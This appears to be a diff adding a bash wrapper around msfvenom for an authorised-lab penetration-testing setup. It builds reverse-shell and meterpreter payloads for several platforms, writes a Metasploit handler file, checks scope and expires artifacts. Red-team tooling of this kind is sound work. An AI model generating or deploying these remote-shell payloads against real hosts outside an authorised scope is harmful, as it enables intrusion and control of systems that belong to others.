@@ -1,0 +1,149 @@
+#!/usr/bin/env bash
+# DRAXOR COMMAND CENTER — authorised-lab payload generator.
+#
+# Guardrails, by design:
+#   * requires --lab and an LHOST that is inside scope.txt
+#   * reverse-shell / meterpreter payloads only, for your own lab hosts
+#   * no encoders, iteration, packing or AV-evasion switches
+#   * every artifact gets a SHA-256 and an engagement README
+#
+#   draxor-payload --list
+#   draxor-payload --lab --lhost 127.0.0.1 --lport 4444 --type linux-shell [--ttl 24]
+#   draxor-payload cleanup [--older-than HOURS]
+#
+# Artifacts expire (default 24h) and are purged automatically before each run;
+# `cleanup` removes expired (or old) engagement folders and logs it.
+set -uo pipefail
+RED=$'\033[38;5;203m'; DIM=$'\033[38;5;245m'; BOLD=$'\033[1m'; RST=$'\033[0m'
+OUT="$HOME/arsenal/payloads"
+SCOPE="$HOME/.config/pranto-arsenal/scope.txt"
+
+types=$'linux-shell\tlinux/x64/shell_reverse_tcp\telf\nlinux-meterpreter\tlinux/x64/meterpreter_reverse_tcp\telf\nwindows-meterpreter\twindows/x64/meterpreter_reverse_tcp\texe\nmacos-shell\tosx/x64/shell_reverse_tcp\tmacho\nphp\tphp/reverse_php\traw\npython\tpython/meterpreter_reverse_tcp\traw\nbash\tcmd/unix/reverse_bash\traw\npowershell\twindows/x64/meterpreter_reverse_tcp\texe'
+list_types() {
+  printf '%s\n' "${BOLD}authorised-lab payload templates${RST}"
+  printf '  %-20s %-44s %s\n' TYPE PAYLOAD FORMAT
+  while IFS=$'\t' read -r name payload fmt; do printf '  %-20s %-44s %s\n' "$name" "$payload" "$fmt"; done <<<"$types"
+  printf '\n%sExample: draxor payload --lab --lhost 127.0.0.1 --lport 4444 --type linux-shell%s\n' "$DIM" "$RST"
+}
+
+purge() {
+  # purge [expired|older] [hours]: remove engagement dirs past their .expires
+  # (default) or older than N hours by their embedded timestamp.
+  local mode="${1:-expired}" maxage="${2:-24}" now d base ts exp removed=0 stamp
+  now=$(date +%s)
+  [ -d "$OUT" ] || { echo "no payload directory yet"; return 0; }
+  for d in "$OUT"/*/; do
+    [ -d "$d" ] || continue
+    base=${d%/}; base=${base##*/}
+    case "$base" in [0-9][0-9][0-9][0-9][0-9][0-9][0-9][0-9]-[0-9][0-9][0-9][0-9][0-9][0-9]-*) ;; *) continue ;; esac
+    if [ "$mode" = "older" ]; then
+      stamp="${base:0:4}-${base:4:2}-${base:6:2} ${base:9:2}:${base:11:2}:${base:13:2}"
+      ts=$(date -d "$stamp" +%s 2>/dev/null) || ts=$now
+      [ $((now - ts)) -ge $((maxage * 3600)) ] || continue
+    else
+      [ -f "$d/.expires" ] || continue
+      exp=$(cat "$d/.expires" 2>/dev/null || echo 0)
+      case "$exp" in ''|*[!0-9]*) exp=0 ;; esac
+      [ "$exp" -le "$now" ] || continue
+    fi
+    rm -rf -- "$d" && echo "removed payload: $base" && removed=$((removed + 1))
+  done
+  [ "$removed" -gt 0 ] || echo "nothing to clean"
+}
+
+if [ "${1:-}" = "cleanup" ]; then
+  shift
+  older=""
+  while [ $# -gt 0 ]; do
+    case "$1" in
+      --older-than) older="${2:-}"; shift ;;
+      *) echo "unknown option: $1" >&2; exit 2 ;;
+    esac
+    shift
+  done
+  purge "${older:+older}" "${older:-24}"
+  [ -x "$HOME/.local/bin/draxor-ledger" ] && "$HOME/.local/bin/draxor-ledger" add "payload cleanup ${older:+older-than ${older}h}" >/dev/null 2>&1 || true
+  exit 0
+fi
+
+lab=0; lhost=""; lport=""; type=""; name=""; ttl=24
+while [ $# -gt 0 ]; do
+  case "$1" in
+    --list) list_types; exit 0 ;;
+    --lab) lab=1 ;;
+    --lhost) lhost="${2:-}"; shift ;;
+    --lport) lport="${2:-}"; shift ;;
+    --type) type="${2:-}"; shift ;;
+    --name) name="${2:-}"; shift ;;
+    --ttl) ttl="${2:-24}"; shift ;;
+    -h|--help) sed -n '2,/^set -/p' "$0" | sed '$d' | sed 's/^# \{0,1\}//'; exit 0 ;;
+    *) echo "unknown option: $1" >&2; exit 2 ;;
+  esac
+  shift
+done
+
+[ "$lab" -eq 1 ] || { echo "refusing: pass --lab and use an LHOST you own" >&2; exit 2; }
+[ -n "$lhost" ] && [ -n "$lport" ] && [ -n "$type" ] || { echo "need --lhost, --lport and --type (see --list)" >&2; exit 2; }
+command -v msfvenom >/dev/null 2>&1 || { echo "msfvenom not installed" >&2; exit 1; }
+"$HOME/.local/bin/pranto-arsenal" scope check "$lhost" >/dev/null 2>&1 || {
+  echo "blocked: $lhost is not in $SCOPE" >&2; exit 1; }
+row=$(awk -F'\t' -v t="$type" '$1==t' <<<"$types")
+[ -n "$row" ] || { echo "unknown type: $type (draxor payload --list)" >&2; exit 2; }
+IFS=$'\t' read -r _ payload fmt <<<"$row"
+
+case "$ttl" in ''|*[!0-9]*) echo "bad --ttl: $ttl (hours)" >&2; exit 2 ;; esac
+purge expired >/dev/null
+
+stamp=$(date +%Y%m%d-%H%M%S)
+dir="$OUT/$stamp-${type}"
+mkdir -p "$dir"
+echo $(( $(date +%s) + ttl * 3600 )) > "$dir/.expires"
+expires_at=$(date -d "@$(cat "$dir/.expires")" '+%Y-%m-%d %H:%M' 2>/dev/null || echo "+${ttl}h")
+[ -n "$name" ] || name="lab-${type}"
+file="$dir/${name}.${fmt}"
+
+printf '%s\n' "${RED}${BOLD}DRAXOR · LAB PAYLOAD${RST}"
+printf '  %-10s %s\n' "payload" "$payload"
+printf '  %-10s %s:%s\n' "listener" "$lhost" "$lport"
+printf '  %-10s %s\n' "output" "$file"
+printf '  %-10s %s\n' "expires" "$expires_at (--ttl ${ttl}h, purge with: draxor payload cleanup)"
+
+if ! msfvenom -p "$payload" LHOST="$lhost" LPORT="$lport" -f "$fmt" -o "$file" >/dev/null 2>"$dir/msfvenom.err"; then
+  echo "msfvenom failed:" >&2; tail -5 "$dir/msfvenom.err" >&2; exit 1
+fi
+chmod 0600 "$file"
+
+cat > "$dir/handler.rc" <<EOF
+use exploit/multi/handler
+set PAYLOAD $payload
+set LHOST $lhost
+set LPORT $lport
+set ExitOnSession false
+run -j
+EOF
+
+sha=$(sha256sum "$file" | cut -d' ' -f1)
+cat > "$dir/README.md" <<EOF
+# DRAXOR lab payload — $stamp
+
+- payload: \`$payload\`
+- listener: \`$lhost:$lport\`
+- artifact: \`$(basename "$file")\`
+- sha256: \`$sha\`
+- scope: \`$lhost\` was present in \`$SCOPE\` at generation time
+- expires: \`$expires_at\` (ttl ${ttl}h) - remove with \`draxor payload cleanup\`
+
+## Run the handler
+
+\`\`\`sh
+msfconsole -q -r "$dir/handler.rc"
+\`\`\`
+
+Only deploy this on hosts you own or are contracted to test. The generator
+refuses encoders, packing and evasion switches; those are not part of the lab
+workflow.
+EOF
+printf '  %-10s %s\n' "sha256" "$sha"
+printf '  %-10s %s\n' "handler" "$dir/handler.rc"
+printf '%s\n' "${DIM}logged to the DRAXOR ledger${RST}"
+[ -x "$HOME/.local/bin/draxor-ledger" ] && "$HOME/.local/bin/draxor-ledger" add "payload $type $lhost:$lport $sha" >/dev/null 2>&1 || true
